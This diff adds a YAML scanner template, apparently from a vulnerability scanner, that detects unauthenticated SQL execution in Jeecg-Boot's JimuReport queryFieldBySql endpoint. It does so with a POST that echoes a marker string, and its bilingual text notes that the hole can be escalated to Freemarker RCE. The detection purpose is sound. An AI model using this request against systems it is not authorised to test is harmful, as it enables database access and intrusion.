@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0487
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /jeecg-boot/jmreport/queryFieldBySql
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"sql":"select ''TSSJMREPORT12345''"}'
+    AdditionalParams: ""
+    Remark: 提交带标记串的查询，验证 jmreport 接口是否未授权执行任意 SQL
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: TSSJMREPORT12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-1336
+CvssScore: "9.8"
+Fingerprint: JeecgBoot
+Lang:
+  - all
+Tags:
+  - sqli
+  - rce
+  - auth-bypass
+  - ssti
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Jeecg-Boot jmreport queryFieldBySql 未授权SQL注入
+    Description: |-
+      Jeecg-Boot 的积木报表接口 /jmreport/queryFieldBySql 默认未鉴权且把 sql 参数直接执行：
+      未认证即可查询数据库（列值随响应回显），并可进一步升级为 Freemarker 模板注入远程代码执行
+      （官方建议禁用 freemarker.template.utility.Execute）。
+      （**查询回显判定**）：未认证 POST {"sql":"select 'TSSJMREPORT12345'"}，响应出现标记串
+      即判定未授权 SQL 执行成立（本模版只回显常量，不读取任何真实数据）。
+      已知边界：修复版/已加鉴权的部署返回 401 或错误（漏报）；接口路径带上下文前缀（无 /jeecg-boot
+      前缀的独立部署）需调整 Url；RCE 升级链请人工在授权环境下验证。
+    Solution: 升级 Jeecg-Boot 到最新版；jmreport 模块增加登录鉴权；按官方建议禁用 Freemarker 高危类（freemarker.template.utility.Execute）。
+    AffectedProducts: Jeecg-Boot 3.x（含 jmreport 积木报表组件）
+  en:
+    Name: Jeecg-Boot jmreport queryFieldBySql Unauthorized SQL Injection
+    Description: |-
+      The JimuReport endpoint /jmreport/queryFieldBySql of Jeecg-Boot is unauthenticated by default
+      and executes the sql parameter directly: unauthenticated database queries with column values echoed in the
+      response, escalatable to Freemarker template-injection RCE (the official guidance disables
+      freemarker.template.utility.Execute).
+      Judgment basis (**query echo judgment**): unauthenticated POST {"sql":"select 'TSSJMREPORT12345'"} — the
+      marker in the response confirms unauthorized SQL execution (this template echoes a constant only, reading
+      no real data).
+      Known limitations: fixed/authenticated deployments return 401 or an error (miss); adjust the Url for
+      context-prefix-free deployments; verify the RCE escalation manually under authorization.
+    Solution: Upgrade Jeecg-Boot to the latest version; add authentication to the jmreport module; disable the Freemarker Execute class per official guidance.
+    AffectedProducts: Jeecg-Boot 3.x (with the JimuReport component)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
